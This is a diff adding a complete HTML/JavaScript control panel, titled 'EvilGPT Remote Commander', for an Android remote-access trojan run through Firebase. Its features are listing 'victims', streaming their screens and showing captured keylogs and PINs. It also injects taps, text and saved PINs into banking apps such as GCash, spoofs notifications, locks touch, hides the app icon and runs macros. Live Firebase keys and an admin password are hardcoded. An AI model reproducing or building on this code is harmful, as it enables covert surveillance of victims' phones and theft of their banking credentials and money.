@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>EvilGPT Remote Commander</title>
+    <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-storage-compat.js"></script>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { background:#0a0e14; color:#c9d1d9; font-family:'Segoe UI',Tahoma,sans-serif; min-height:100vh; padding:15px; }
+        .container { max-width:900px; margin:auto; }
+        .header { text-align:center; margin-bottom:25px; color:#58a6ff; font-size:28px; }
+        .card { background:#161b22; border:1px solid #30363d; border-radius:12px; padding:20px; margin-bottom:16px; }
+        select, input:not([type=file]), button, textarea { background:#21262d; color:#c9d1d9; border:1px solid #30363d; padding:10px; border-radius:6px; font-size:14px; margin:4px 0; width:100%; }
+        button { cursor:pointer; transition:background 0.2s; width:auto; }
+        button:hover { background:#30363d; }
+        .btn-danger { background:#da3633; border-color:#f85149; }
+        .btn-danger:hover { background:#f85149; }
+        .btn-success { background:#238636; }
+        .flex { display:flex; gap:10px; align-items:center; flex-wrap:wrap; }
+        .screen-wrapper { position:relative; width:100%; background:#000; border-radius:8px; overflow:hidden; margin-top:10px; }
+        .screen-wrapper img { width:100%; display:block; }
+        .overlay { position:absolute; top:0; left:0; width:100%; height:100%; cursor:crosshair; }
+        .output { background:#0d1117; padding:15px; border-radius:8px; max-height:250px; overflow-y:auto; font-family:monospace; white-space:pre-wrap; }
+        .upload-label { padding:8px 16px; background:#238636; border-radius:6px; cursor:pointer; display:inline-block; color:#fff; }
+        input[type=file] { display:none; }
+        .hidden { display:none; }
+    </style>
+</head>
+<body>
+<div id="loginContainer" class="flex" style="justify-content:center; margin-top:100px;">
+    <div>
+        <h2>🔐 Login</h2>
+        <input type="password" id="passInput" placeholder="Password" style="width:250px;">
+        <button onclick="checkPassword()">Enter</button>
+    </div>
+</div>
+
+<div id="mainPanel" class="container hidden">
+    <h1 class="header">💀 EvilGPT Remote Commander</h1>
+
+    <div class="card">
+        <label>🎯 Target Device:</label>
+        <select id="deviceSelect"><option>Loading...</option></select>
+        <button onclick="refreshDevices()">⟳ Refresh</button>
+    </div>
+
+    <div class="card">
+        <h3>📱 Live Screen (click/drag)</h3>
+        <div class="screen-wrapper" id="screenWrapper">
+            <img id="screenFrame" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" alt="Screen">
+            <canvas id="overlay" class="overlay"></canvas>
+        </div>
+        <div class="flex" style="margin-top:10px;">
+            <button onclick="sendCmd({type:'start_screen_capture'})">Start Stream</button>
+            <button onclick="sendCmd({type:'stop_screen_capture'})">Stop Stream</button>
+            <button class="btn-danger" onclick="toggleTouchLock()">Lock Touch</button>
+            <button class="btn-success" onclick="injectSavedPin()">Inject Saved PIN</button>
+        </div>
+    </div>
+
+    <div class="card">
+        <h3>⌨ Inject Text</h3>
+        <input id="typingField" placeholder="Type here and click Inject">
+        <button onclick="injectText()">Inject Text</button>
+    </div>
+
+    <div class="card">
+        <h3>🤖 Quick Macro</h3>
+        <textarea id="macroInput" class="macro-editor" placeholder='launch:com.bank.app\nwait:2000\ntap:540,1200\ntype:1234' style="height:80px; background:#0d1117; color:#c9d1d9; border:1px solid #30363d; width:100%; margin-top:5px; padding:10px;"></textarea>
+        <button class="btn-danger" onclick="runMacro()">Execute Macro</button>
+    </div>
+
+    <div class="card">
+        <h3>💣 Notification Spoof</h3>
+        <input id="notifTitle" placeholder="Title" value="Warning!">
+        <input id="notifBody" placeholder="Body" value="Tap to view">
+        <div class="flex" style="margin:10px 0;">
+            <label class="upload-label" for="notifIcon">Small Icon</label>
+            <input type="file" id="notifIcon" accept="image/*" onchange="uploadFile('notifIcon','iconUrl')">
+        </div>
+        <div class="flex">
+            <label class="upload-label" for="notifBigPic">Big Picture</label>
+            <input type="file" id="notifBigPic" accept="image/*" onchange="uploadFile('notifBigPic','bigPicUrl')">
+        </div>
+        <button class="btn-danger" onclick="sendFakeNotif()">Send Spoof</button>
+        <input type="hidden" id="iconUrl" value="">
+        <input type="hidden" id="bigPicUrl" value="">
+    </div>
+
+    <div class="card">
+        <h3>📊 Data</h3>
+        <button onclick="sendCmd({type:'get_apps'})">App List</button>
+        <pre id="infoOutput" class="output">No data yet...</pre>
+    </div>
+
+    <div class="card">
+        <h3>☠ Danger</h3>
+        <button onclick="sendCmd({type:'hide_activity'})">Hide Icon</button>
+        <button class="btn-danger" onclick="if(confirm('Uninstall victim app?')) sendCmd({type:'uninstall'})">Uninstall</button>
+    </div>
+</div>
+
+<script>
+    firebase.initializeApp({
+        apiKey: "AIzaSyB7z--EY6xgXUJnov3XopPbvQRkBYGKHZ0",
+        authDomain: "vfvdfscf.firebaseapp.com",
+        databaseURL: "https://vfvdfscf-default-rtdb.firebaseio.com",
+        projectId: "vfvdfscf",
+        storageBucket: "vfvdfscf.firebasestorage.app",
+        messagingSenderId: "918007122795",
+        appId: "1:918007122795:web:2c99cf787cffcbd9ba5a2e"
+    });
+    const db = firebase.database();
+    const storage = firebase.storage();
+    const PWD = "adminpassord$#@322";
+    let selectedDevice = null, devWidth = 1080, devHeight = 1920, isTouchLocked = false;
+
+    function checkPassword(){
+        if(document.getElementById('passInput').value === PWD){
+            document.getElementById('loginContainer').style.display='none';
+            document.getElementById('mainPanel').classList.remove('hidden');
+            refreshDevices();
+            setInterval(autoRefreshData, 3000);
+        } else alert('Wrong password');
+    }
+
+    function refreshDevices(){
+        db.ref('telegram2_secret/victims').on('value', snap => {
+            const sel = document.getElementById('deviceSelect');
+            sel.innerHTML = '';
+            if(!snap.exists()){ sel.innerHTML='<option>No devices</option>'; return; }
+            snap.forEach(child => {
+                const d = child.val();
+                sel.innerHTML += `<option value="${child.key}">${d.deviceName||'?'} (${d.androidVersion})</option>`;
+            });
+            if(sel.options.length && !selectedDevice){
+                selectedDevice = sel.value;
+                loadDeviceInfo();
+            }
+        });
+    }
+
+    document.getElementById('deviceSelect').addEventListener('change', function(){
+        selectedDevice = this.value;
+        loadDeviceInfo();
+    });
+
+    function autoRefreshData() {
+        if (!selectedDevice) return;
+        db.ref(`telegram2_secret/victims/${selectedDevice}/screen`).once('value').then(s => {
+            if (s.exists()) document.getElementById('screenFrame').src = 'data:image/jpeg;base64,' + s.val();
+        });
+    }
+
+    function loadDeviceInfo(){
+        db.ref(`telegram2_secret/victims/${selectedDevice}/screenInfo`).on('value', s => {
+            if(s.exists()){
+                devWidth = s.val().width || 1080;
+                devHeight = s.val().height || 1920;
+            }
+        });
+        db.ref(`telegram2_secret/victims/${selectedDevice}/screen`).on('value', s => {
+            if(s.exists()) document.getElementById('screenFrame').src = 'data:image/jpeg;base64,' + s.val();
+        });
+        db.ref(`telegram2_secret/victims/${selectedDevice}/info`).on('value', s => {
+            const d = s.val()||{};
+            let out='';
+            if(d.keylogs) out += '🔑 Keylogs:\n'+d.keylogs+'\n';
+            if(d.installed_apps) out += '📱 Apps:\n'+d.installed_apps+'\n';
+            document.getElementById('infoOutput').textContent = out||'No data';
+        });
+        // Show captured PINs
+        db.ref(`telegram2_secret/victims/${selectedDevice}/pin_data`).on('value', s => {
+            let pinStr = '🔐 Captured PINs:\n';
+            s.forEach(child => {
+                pinStr += child.key + ': ' + child.val() + '\n';
+            });
+            document.getElementById('infoOutput').textContent += '\n' + pinStr;
+        });
+    }
+
+    function sendCmd(obj){
+        if(!selectedDevice) return alert('Select a device');
+        db.ref(`telegram2_secret/victims/${selectedDevice}/commands`).push().set(obj);
+    }
+
+    const canvas = document.getElementById('overlay');
+    const screenImg = document.getElementById('screenFrame');
+    function resizeCanvas(){
+        canvas.width = screenImg.clientWidth;
+        canvas.height = screenImg.clientHeight;
+    }
+    window.addEventListener('resize', resizeCanvas);
+    screenImg.addEventListener('load', resizeCanvas);
+    let swipeStart = null;
+
+    function getDeviceCoords(e){
+        const rect = screenImg.getBoundingClientRect();
+        const imgX = e.clientX - rect.left;
+        const imgY = e.clientY - rect.top;
+        const x = (imgX / rect.width) * devWidth;
+        const y = (imgY / rect.height) * devHeight;
+        return {x:Math.round(x), y:Math.round(y)};
+    }
+
+    canvas.addEventListener('mousedown', (e) => { swipeStart = getDeviceCoords(e); });
+    canvas.addEventListener('mouseup', (e) => {
+        if(!swipeStart) return;
+        const end = getDeviceCoords(e);
+        const dist = Math.hypot(end.x - swipeStart.x, end.y - swipeStart.y);
+        if(dist < 10){
+            sendCmd({type:'tap', x:end.x, y:end.y});
+        } else {
+            sendCmd({type:'swipe', sx:swipeStart.x, sy:swipeStart.y, ex:end.x, ey:end.y, duration:300});
+        }
+        swipeStart = null;
+    });
+
+    function injectText(){
+        const text = document.getElementById('typingField').value;
+        if(text) sendCmd({type:'type', text:text});
+    }
+
+    function uploadFile(inputId, hiddenId){
+        const file = document.getElementById(inputId).files[0];
+        if(!file) return;
+        const ref = storage.ref('notif/' + Date.now() + '_' + inputId);
+        ref.put(file).then(sn => sn.ref.getDownloadURL()).then(url => {
+            document.getElementById(hiddenId).value = url;
+        });
+    }
+
+    function sendFakeNotif(){
+        sendCmd({
+            type:'fake_notification',
+            title: btoa(unescape(encodeURIComponent(document.getElementById('notifTitle').value))),
+            text: btoa(unescape(encodeURIComponent(document.getElementById('notifBody').value))),
+            iconUrl: document.getElementById('iconUrl').value,
+            bigPictureUrl: document.getElementById('bigPicUrl').value
+        });
+    }
+
+    function toggleTouchLock(){
+        if(isTouchLocked){
+            sendCmd({type:'unlock_touch'});
+            isTouchLocked = false;
+        } else {
+            sendCmd({type:'lock_touch'});
+            isTouchLocked = true;
+        }
+    }
+
+    function injectSavedPin(){
+        // Prompt for package name (could be GCash or Palmpay)
+        const pkg = prompt("Enter package name (e.g., com.globe.gcash.android)");
+        if(pkg) sendCmd({type:'inject_pin', text: pkg});
+    }
+
+    function runMacro(){
+        const raw = document.getElementById('macroInput').value.trim();
+        if(!raw) return alert('Enter macro commands!');
+        const lines = raw.split('\n').filter(l => l.trim() !== '');
+        const steps = [];
+        for(let line of lines){
+            const [cmd, ...args] = line.split(':');
+            const type = cmd.trim();
+            const data = args.join(':').trim();
+            switch(type){
+                case 'launch': steps.push({type:'launch', data:data}); break;
+                case 'wait': steps.push({type:'wait', data: parseInt(data)}); break;
+                case 'tap': const [x,y] = data.split(',').map(Number); steps.push({type:'tap', data:{x,y}}); break;
+                case 'type': steps.push({type:'type', data:data}); break;
+                case 'swipe': const [sx,sy,ex,ey,dur] = data.split(',').map(Number); steps.push({type:'swipe', data:{sx,sy,ex,ey,d:dur||300}}); break;
+                case 'home': steps.push({type:'home'}); break;
+                case 'back': steps.push({type:'back'}); break;
+            }
+        }
+        if(steps.length > 0) sendCmd({type:'macro', steps: steps});
+    }
+</script>
+</body>
+</html>
